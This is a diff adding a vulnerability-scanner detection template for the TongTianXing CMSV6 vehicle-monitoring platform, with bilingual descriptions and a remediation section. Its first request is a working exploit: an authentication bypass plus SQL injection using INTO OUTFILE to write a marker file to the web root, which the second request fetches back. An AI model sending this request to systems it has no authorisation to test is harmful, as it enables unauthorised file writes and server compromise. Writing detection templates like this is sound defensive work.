@@ -1,0 +1,97 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-tongtianxing-delete-filewrite
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+    - Method: GET
+      Url: /run_stop/delete.do;downloadLogger.action?ids=1%29+union+select+0x7473376633613963326538623164347036+into+OUTFILE+%27..%2F..%2Ftomcat%2Fwebapps%2Fgpsweb%2Fts7f3a9c2e8b1d4p6.txt%27+--+a&loadAll=1
+      Headers: 'User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36'
+      PostData: ""
+      AdditionalParams: ""
+      Remark: ids 参数 UNION 注入 INTO OUTFILE，向 Web 根写只含固定标记的探测文件
+      ExecuteCondition: ""
+    - Method: GET
+      Url: /ts7f3a9c2e8b1d4p6.txt
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: 回取探测文件，验证注入写文件确实生效
+      ExecuteCondition: ""
+MatchRules:
+    - MatchType: text
+      ResponseIndex: 1
+      Target: body
+      Condition: contains
+      Content: ts7f3a9c2e8b1d4p6
+      Logic: ""
+      SpecialRules: []
+    - MatchType: status
+      ResponseIndex: 1
+      Target: status
+      Condition: contains
+      Content: "200"
+      Logic: and
+      SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "9.8"
+Fingerprint: 通天星CMSV6
+Lang:
+    - java
+Tags:
+    - sqli
+    - file-write
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+    cn:
+        Name: 通天星CMSV6 delete.do SQL注入写文件（取回验证）
+        Description: |
+            通天星 CMSV6 车载定位监控平台 /run_stop/delete.do（借助 ;downloadLogger.action 绕过鉴权）
+            的 ids 参数存在 SQL 注入，且 MySQL 具备 FILE 权限时可通过 INTO OUTFILE 向 Web 目录写文件。
+            判定依据（两步取回验证）：第 1 步 UNION SELECT 十六进制固定标记写入
+            gpsweb/ts7f3a9c2e8b1d4p6.txt（探测版，不写 webshell），第 2 步 GET /ts7f3a9c2e8b1d4p6.txt，
+            仅当文件真实落盘且含标记才命中，误报率低。
+            已知边界：需数据库账号具备 FILE 权限且路径拼接正确；secure_file_priv 限制时探测失败。
+        Solution: |
+            升级通天星 CMSV6 至官方修复版本；对 ids 参数做强类型/白名单校验；数据库账号回收 FILE
+            权限并设置 secure_file_priv。
+        AffectedProducts: ""
+    en:
+        Name: TTL CMSV6 delete.do SQL Injection File Write (Fetch-back Verify)
+        Description: |
+            The ids parameter of /run_stop/delete.do on TTL (TongTianXing) CMSV6 platforms (auth bypassed
+            via the ;downloadLogger.action suffix) is SQL injectable; with MySQL FILE privilege,
+            INTO OUTFILE writes files under the web root.
+            Detection (two-step fetch-back): step 1 unions a hex-encoded fixed marker into
+            gpsweb/ts7f3a9c2e8b1d4p6.txt (probe version, no webshell written); step 2 GETs the file.
+            A hit requires the file to exist with the marker inside, giving low false positives.
+            Known limits: requires DB FILE privilege and a correct path; fails under secure_file_priv
+            restrictions.
+        Solution: |
+            Upgrade CMSV6 to the patched release; validate ids with strong typing/whitelist; revoke DB
+            FILE privilege and set secure_file_priv.
+        AffectedProducts: ""
+PocType: ""
+AddTime: 0001-01-01T00:00:00Z
+References: ""
+TestConfig:
+    RequestSource: ""
+    ForceHttps: false
+    EngineNode: ""
+    RequestData: ""
+    ResponseData: ""
+PocNum: 0
+SearchText: ""
+Hash: ""
+Vip: 0
